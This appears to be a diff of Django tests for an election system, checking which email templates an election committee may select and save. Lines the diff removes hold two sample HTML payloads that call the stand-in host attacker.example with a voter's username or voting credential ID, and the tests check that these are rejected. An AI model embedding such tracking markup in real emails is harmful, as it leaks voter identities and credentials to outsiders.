@@ -10,6 +10,7 @@ from post_office.models import EmailTemplate
 from core.freeipa.group import FreeIPAGroup
 from core.models import Candidate, Election, Membership, MembershipType
 from core.permissions import ASTRA_ADD_ELECTION, ASTRA_CHANGE_SYSTEM_EMAIL_TEMPLATE
+from core.tests.test_election_email_tracking_check import TRACKING_HTML
 from core.tests.utils_test_data import (
     FAR_FUTURE,
     ensure_core_categories,
@@ -330,11 +331,14 @@ class ElectionEditEmailPermissionTests(TestCase):
         login_as_freeipa(self.client, "elector")
         self.enterContext(patch_election_groups(_COMMITTEE))
         grant_permission("elector", ASTRA_ADD_ELECTION)
-        self.template = EmailTemplate.objects.create(
-            name="picked", subject="Picked subject", html_content="<p>Picked</p>", content="Picked text"
+        self.template, _ = EmailTemplate.objects.update_or_create(
+            name=settings.ELECTION_VOTING_CREDENTIAL_EMAIL_TEMPLATE_NAME,
+            defaults={"subject": "Picked subject", "html_content": "<p>Picked</p>", "content": "Picked text"},
         )
 
-    def _save_new_draft(self, *, subject: str, html_content: str, text_content: str):
+    def _save_new_draft(
+        self, *, subject: str, html_content: str, text_content: str, email_template_id: int | None = None
+    ):
         now = timezone.now()
         with patch_freeipa_users(make_freeipa_user("elector")):
             return self.client.post(
@@ -347,7 +351,7 @@ class ElectionEditEmailPermissionTests(TestCase):
                     "end_datetime": (now + datetime.timedelta(days=2)).strftime("%Y-%m-%dT%H:%M"),
                     "number_of_seats": "1",
                     "quorum": "10",
-                    "email_template_id": str(self.template.pk),
+                    "email_template_id": str(email_template_id or self.template.pk),
                     "subject": subject,
                     "html_content": html_content,
                     "text_content": text_content,
@@ -370,7 +374,7 @@ class ElectionEditEmailPermissionTests(TestCase):
         self.assertEqual(resp.status_code, 403)
         self.assertFalse(Election.objects.exists())
 
-    def test_election_committee_can_save_the_selected_templates_content(self) -> None:
+    def test_election_committee_can_save_the_credential_templates_content(self) -> None:
         # The editor loads the template's content and posts it back, with browser newline folding.
         resp = self._save_new_draft(
             subject="Picked subject", html_content="<p>Picked</p>\r\n", text_content="Picked text"
@@ -378,6 +382,24 @@ class ElectionEditEmailPermissionTests(TestCase):
 
         self.assertEqual(resp.status_code, 200)
         self.assertEqual(Election.objects.get().voting_email_subject, "Picked subject")
+
+    def test_election_committee_cannot_select_a_template_written_outside_the_system_templates(self) -> None:
+        # A Send Mail holder can create any number of ordinary templates; the voting email is not theirs to pick.
+        other = EmailTemplate.objects.create(
+            name="by-a-send-mail-user", subject="Other subject", html_content="<p>Other</p>", content="Other text"
+        )
+
+        for html_content, template_id in (("<p>Other</p>", other.pk), ("", other.pk)):
+            with self.subTest(html_content=html_content):
+                resp = self._save_new_draft(
+                    subject="Other subject" if html_content else "",
+                    html_content=html_content,
+                    text_content="Other text" if html_content else "",
+                    email_template_id=template_id,
+                )
+
+                self.assertEqual(resp.status_code, 403)
+        self.assertFalse(Election.objects.exists())
 
     def test_restricted_template_features_are_rejected_at_save_not_at_election_start(self) -> None:
         grant_permission("elector", ASTRA_CHANGE_SYSTEM_EMAIL_TEMPLATE)
@@ -393,10 +415,7 @@ class ElectionEditEmailPermissionTests(TestCase):
     def test_snapshot_that_could_report_who_opened_the_email_is_rejected_at_save(self) -> None:
         grant_permission("elector", ASTRA_CHANGE_SYSTEM_EMAIL_TEMPLATE)
 
-        for html_content in (
-            '<img src="https://attacker.example/?u={{ username }}">',
-            '<a href="https://attacker.example/?c={{ credential_public_id }}">vote</a>',
-        ):
+        for html_content in TRACKING_HTML:
             with self.subTest(html_content=html_content):
                 resp = self._save_new_draft(subject="Vote", html_content=html_content, text_content="Vote")
 
